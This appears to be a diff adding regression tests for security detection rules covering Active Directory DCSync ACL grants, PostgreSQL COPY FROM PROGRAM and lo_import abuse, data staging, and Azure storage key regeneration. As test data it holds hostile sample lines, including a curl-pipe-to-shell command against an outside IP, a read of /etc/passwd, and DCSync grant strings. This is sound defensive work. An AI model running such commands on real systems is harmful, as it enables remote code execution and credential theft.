@@ -20856,6 +20856,180 @@ function goCaseWords(src: string, probe: string): string[] {
   }
 }
 
+
+// ── 886. The right being used was detected; the right being GRANTED was not ─
+//
+// DCSync had two rules on it, both reading 4662 with the replication extended
+// right — the attack in progress. Nothing in the library read
+// `nTSecurityDescriptor` at all, so the ACL change that HANDS OUT that right
+// was invisible. That grant is the single most common privilege-escalation path
+// BloodHound finds, and it is taken once from a foothold and used days later:
+// detecting only the use means detecting it only after it has worked.
+//
+// Fixing it exposed the opposite defect in the rule next door. `Active
+// Directory Replication to Non-DC` matched the bare GUID wherever it appeared,
+// with no requirement that a replication had happened — so the grant read as a
+// replication, and so did the REMOVAL. A security team cleaning up the backdoor
+// raised a critical alert saying replication had occurred, which is the
+// rules:healthy failure class: a rule firing on the state it exists to protect.
+{
+  const compile886 = (file: string, name: string) => {
+    const src = read(file).replace(/^[ \t]*\/\/[^\n]*$/gm, "");
+    const at = src.indexOf(`name: "${name}"`);
+    ok(at >= 0, `886: the rule "${name}" is in the library`);
+    const blk = src.slice(at, src.indexOf("ruleLogic", at));
+    const pos: RegExp[] = [], neg: RegExp[] = [];
+    for (const m of blk.matchAll(/operator: "(not_)?regex", value: "((?:[^"\\]|\\.)*)"/g)) {
+      const cleaned = (JSON.parse('"' + m[2] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
+      ok(cleaned.length <= 500, `886: "${name}" stays inside the 500-char shape cap  [${cleaned.length}]`);
+      (m[1] ? neg : pos).push(new RegExp(cleaned, "i"));
+    }
+    return (line: string) => pos.every((r) => r.test(line)) && !neg.some((r) => r.test(line));
+  };
+  const firesAcl = compile886("server/rules/pack02-cloud-security-rules.ts", "Active Directory Domain Object ACL Backdoored");
+  const firesRepl = compile886("server/rules/pack09-final-batch-miscellaneous-advanced-detection.ts", "Active Directory Replication to Non-DC");
+
+  const e5136 = (dn: string, attr: string, type: string, value: string) =>
+    `EventID=5136 Directory Service Changes: Object DN: ${dn} Attribute: ${attr} Type: ${type} Subject Account Name: jdoe Value: ${value}`;
+  const FULL = "(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;S-1-5-21-1-2-3-1105)";
+  const DCSYNC = "(OA;;CR;1131f6ad-9c07-11d1-f79f-00c04fc2dcd2;;S-1-5-21-1-2-3-1105)";
+
+  for (const [line, want, why] of [
+    [e5136("DC=corp,DC=local", "nTSecurityDescriptor", "Value Added", FULL), true,
+      "full control granted on the domain object — WRITE_DAC and WRITE_OWNER land adjacent as WDWO in the serialised right set"],
+    [e5136("DC=corp,DC=local", "nTSecurityDescriptor", "Value Added", DCSYNC), true,
+      "the DS-Replication-Get-Changes-All right granted by GUID, which is a DCSync grant and nothing else"],
+    [e5136("DC=corp,DC=local", "nTSecurityDescriptor", "Value Deleted", DCSYNC), false,
+      "the same right being REMOVED — remediation, carrying every token of the attack"],
+    [e5136("OU=Sales,DC=corp,DC=local", "nTSecurityDescriptor", "Value Added", FULL), false,
+      "delegation on an OU, which is ordinary administration and would bury the domain-root case"],
+    [e5136("CN=AdminSDHolder,CN=System,DC=corp,DC=local", "nTSecurityDescriptor", "Value Added", FULL), false,
+      "AdminSDHolder, which has its own rule — two alerts for one event is worse than one"],
+    [e5136("DC=corp,DC=local", "gPLink", "Value Added", "[LDAP://cn={GUID},cn=policies]"), false,
+      "a GPO linked at the domain root: same object, same event id, not a security descriptor"],
+  ] as Array<[string, boolean, string]>) {
+    ok(firesAcl(line) === want, `886: the ACL rule ${want ? "fires on" : "stays quiet on"} ${why}`);
+  }
+  // Both halves of condition one are load-bearing: written as one alternation
+  // the first time, the leading branch matched any line carrying the attribute
+  // and made the event-id requirement decorative.
+  // This is the line that pins condition one, and the first attempt did not.
+  // An assertion without `Object DN:` is rejected by condition TWO, so it
+  // passed with the event-id requirement removed — the check was guarding
+  // nothing. PowerView enumerating the domain ACL carries the attribute, the
+  // domain-root DN and the right, and no event id: it is RECONNAISSANCE, the
+  // step before the grant, and reading the descriptor is not changing it.
+  ok(!firesAcl("powerview: Get-DomainObjectAcl Object DN: DC=corp,DC=local nTSecurityDescriptor ActiveDirectoryRights: GenericAll SecurityIdentifier: S-1-5-21-1-2-3-1105"),
+    "886: …and a tool ENUMERATING the descriptor is not a change to it — only a directory-service audit event is");
+
+  // The rule next door, on the same three lines.
+  ok(!firesRepl(e5136("DC=corp,DC=local", "nTSecurityDescriptor", "Value Deleted", DCSYNC)),
+    "886: removing the backdoor no longer reads as replication from a non-DC — it did, at critical");
+  ok(!firesRepl(e5136("DC=corp,DC=local", "nTSecurityDescriptor", "Value Added", DCSYNC)),
+    "886: …nor does the grant, which the ACL rule above owns and can tell the direction of");
+  ok(firesRepl("[EventID 4662] Account Name: svc_backup Object Type: domainDNS Properties: {1131f6ad-9c07-11d1-f79f-00c04fc2dcd2} Accesses: Control Access"),
+    "886: …while a genuine 4662 replication access still fires, which is the event this rule is for");
+}
+
+// ── 887. xp_cmdshell had a rule; the same primitive in PostgreSQL did not ───
+//
+// `Database Stored Procedure Abuse` read xp_cmdshell, sp_OACreate, OPENROWSET —
+// SQL Server, all of it. `COPY … FROM PROGRAM` runs a shell command as the
+// postgres OS account: the identical primitive, on the database a small
+// business is most likely to be running, and nothing read it.
+{
+  const src887 = read("server/rules/pack02-cloud-security-rules.ts").replace(/^[ \t]*\/\/[^\n]*$/gm, "");
+  const at = src887.indexOf('name: "Database Stored Procedure Abuse"');
+  ok(at >= 0, "887: the stored-procedure rule is still in the library");
+  const blk = src887.slice(at, src887.indexOf("ruleLogic", at));
+  const m = /operator: "regex", value: "((?:[^"\\]|\\.)*)"/.exec(blk);
+  const cleaned = (JSON.parse('"' + (m?.[1] ?? "") + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
+  ok(cleaned.length <= 500, `887: the pattern stays inside the 500-char shape cap  [${cleaned.length}]`);
+  const re = new RegExp(cleaned, "i");
+  for (const [line, want, why] of [
+    ["LOG: statement: COPY cmd_out FROM PROGRAM 'curl -s http://203.0.113.9/p | sh'", true,
+      "COPY FROM PROGRAM — a shell command run as the postgres account"],
+    ["LOG: statement: COPY audit_out TO PROGRAM 'gzip > /tmp/a.gz'", true, "…and the outbound direction"],
+    ["LOG: statement: SELECT lo_import('/etc/passwd')", true, "lo_import, the file-read half"],
+    ["LOG: statement: COPY customers FROM '/data/import.csv' WITH CSV HEADER", false,
+      "a routine bulk import — COPY is the same statement, and FROM a file is not FROM PROGRAM"],
+    ["Configuration option 'xp_cmdshell' changed from 0 to 1", true,
+      "the SQL Server side the rule already read, which must keep working"],
+  ] as Array<[string, boolean, string]>) {
+    ok(re.test(line) === want, `887: the rule ${want ? "reads" : "ignores"} ${why}`);
+  }
+
+  // The CSV-import decoy written for the rule above then caught a THIRD path
+  // defect in "Bulk File Download / Data Staging" — a rule whose own comment
+  // already records two. Its verb got a lookaround guard so `download` would
+  // stop matching `\\Downloads\\`; the NOUN never did, so `/data/` supplied the
+  // word "data" and every PostgreSQL bulk import counted toward a 50-per-user
+  // staging window. That is the argument for writing decoys: this was found by
+  // one aimed at something else.
+  const staging = read("server/rules/pack01-gaps-found-by-sweeping-the-library-for-security.ts")
+    .replace(/^[ \t]*\/\/[^\n]*$/gm, "");
+  const sAt = staging.indexOf('name: "Bulk File Download / Data Staging"');
+  ok(sAt >= 0, "887: the data-staging rule is still in the library");
+  const sm = /operator: "regex", value: "((?:[^"\\]|\\.)*)"/.exec(staging.slice(sAt, staging.indexOf("ruleLogic", sAt)));
+  const sre = new RegExp((JSON.parse('"' + (sm?.[1] ?? "") + '"') as string).replace(/^\(\?[imsx]+\)/i, ""), "i");
+  for (const [line, want, why] of [
+    ["COPY customers FROM '/data/import.csv' WITH CSV HEADER", false,
+      "a bulk CSV import — the word `data` here is a DIRECTORY, not the object of the verb"],
+    ["psql: COPY sales FROM '/var/data/feed.csv'", false, "…the same, one path deeper"],
+    ["FileCreate C:\\Users\\bob\\Downloads\\report.pdf", false,
+      "the Downloads-folder case the rule already guarded, which must stay guarded"],
+    ["user jdoe exported 900 customer records to a zip", true, "a real export, where the noun is the object"],
+    ["copied 500 files to \\\\fs01\\staging", true, "…and a real copy"],
+    ["archiving customer data for retention", true, "…and the wording the rule was widened to catch"],
+  ] as Array<[string, boolean, string]>) {
+    ok(sre.test(line) === want, `887: the staging rule ${want ? "counts" : "ignores"} ${why}`);
+  }
+}
+
+
+// ── 888. A storage key regenerated, and the one that was left alone ────────
+//
+// Azure storage account keys are a shared secret that grants full control of
+// every blob and bypasses Entra ID entirely — no RBAC evaluation, no sign-in
+// record, no conditional access. Nothing in the library read them.
+//
+// `regenerateKey` is the half that is clean: rare, destructive, and it
+// invalidates every existing client at once. `listKeys` is deliberately NOT a
+// rule, and the reasoning is recorded beside it in source — that record is
+// identical whether an attacker is stealing the key or Terraform is reading it
+// on apply, and the volumetric form fails for the same reason a bulk
+// NSG-deletion rule was rejected. This gate pins the decision so it is not
+// quietly reversed.
+{
+  const src888 = read("server/rules/pack02-cloud-security-rules.ts");
+  const code888 = src888.replace(/^[ \t]*\/\/[^\n]*$/gm, "");
+  const at = code888.indexOf('name: "Azure Storage Account Keys Regenerated"');
+  ok(at >= 0, "888: the storage-key rule is in the library");
+  const blk = code888.slice(at, code888.indexOf("ruleLogic", at));
+  const pos: RegExp[] = [], neg: RegExp[] = [];
+  for (const m of blk.matchAll(/operator: "(not_)?regex", value: "((?:[^"\\]|\\.)*)"/g)) {
+    const cleaned = (JSON.parse('"' + m[2] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
+    ok(cleaned.length <= 500, `888: the pattern stays inside the 500-char shape cap  [${cleaned.length}]`);
+    (m[1] ? neg : pos).push(new RegExp(cleaned, "i"));
+  }
+  const fires = (line: string) => pos.every((r) => r.test(line)) && !neg.some((r) => r.test(line));
+  for (const [line, want, why] of [
+    ["Microsoft.Storage/storageAccounts/regenerateKey/action Succeeded", true,
+      "keys regenerated, which cuts off every existing client at once"],
+    ["Microsoft.Storage/storageAccounts/regenerateKey/action Failed", false,
+      "a call the platform refused, which regenerated nothing"],
+    ["Microsoft.Storage/storageAccounts/listKeys/action Succeeded", false,
+      "a key being READ — identical whether it is theft or Terraform on apply"],
+    ["Microsoft.Storage/storageAccounts/write Succeeded", false, "an unrelated storage operation"],
+  ] as Array<[string, boolean, string]>) {
+    ok(fires(line) === want, `888: the rule ${want ? "fires on" : "stays quiet on"} ${why}`);
+  }
+  // The decision about listKeys is worth more than the absence of a rule: the
+  // absence alone reads as an oversight, and the next reader fills it.
+  ok(/NOT A RULE:[^\n]{0,80}listKeys/.test(src888),
+    "888: …and the reason listKeys is not a rule is recorded in source, so it is not re-derived and shipped");
+}
+
 console.log("\n═══════════════════════════════════════════════════");
 console.log(`  Security regression gate: ${passed} passed, ${failed} failed`);
 console.log("═══════════════════════════════════════════════════");
